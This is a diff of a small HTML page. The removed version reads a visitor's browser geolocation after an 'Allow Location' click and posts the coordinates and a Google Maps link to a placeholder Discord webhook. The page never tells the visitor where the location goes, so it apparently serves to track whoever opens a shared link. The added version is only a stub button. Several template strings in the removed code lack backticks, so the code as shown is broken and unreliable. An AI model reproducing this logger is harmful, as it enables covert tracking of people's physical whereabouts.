@@ -1,55 +1,13 @@
-
 <!DOCTYPE html>
 <html>
-<head>
-  <title>Share Location</title>
-</head>
-<body style="text-align:center; font-family:Arial; margin-top:50px;">
-
-  <h2>Allow location access</h2>
-  <button onclick="sendLocation()">Allow Location</button>
-  <p id="status"></p>
+<body>
+  <button onclick="sendLocation()">Click</button>
+  <p id="status">Waiting...</p>
 
   <script>
-    const WEBHOOK_URL = "PUT_YOUR_DISCORD_WEBHOOK_HERE";
-
     function sendLocation() {
-      const status = document.getElementById("status");
-      status.innerText = "Step 1: Button clicked ✅";
-
-      if (!navigator.geolocation) {
-        status.innerText = "ERROR: Geolocation not supported";
-        return;
-      }
-
-      navigator.geolocation.getCurrentPosition(
-        async (pos) => {
-          const lat = pos.coords.latitude;
-          const lon = pos.coords.longitude;
-          const maps = https://maps.google.com/?q=${lat},${lon};
-
-          status.innerText = Step 2: Got location ✅ (${lat}, ${lon});
-
-          try {
-            const res = await fetch(WEBHOOK_URL, {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify({
-                content: 📍 Location received\n${maps}\nLat: ${lat}\nLon: ${lon}
-              })
-            });
-
-            status.innerText = Step 3: Sent to Discord ✅ (HTTP ${res.status});
-          } catch (e) {
-            status.innerText = "ERROR sending to Discord: " + e;
-          }
-        },
-        (err) => {
-          status.innerText = "ERROR getting location: " + err.message;
-        }
-      );
+      document.getElementById("status").innerText = "Button clicked ✅";
     }
   </script>
-
 </body>
 </html>
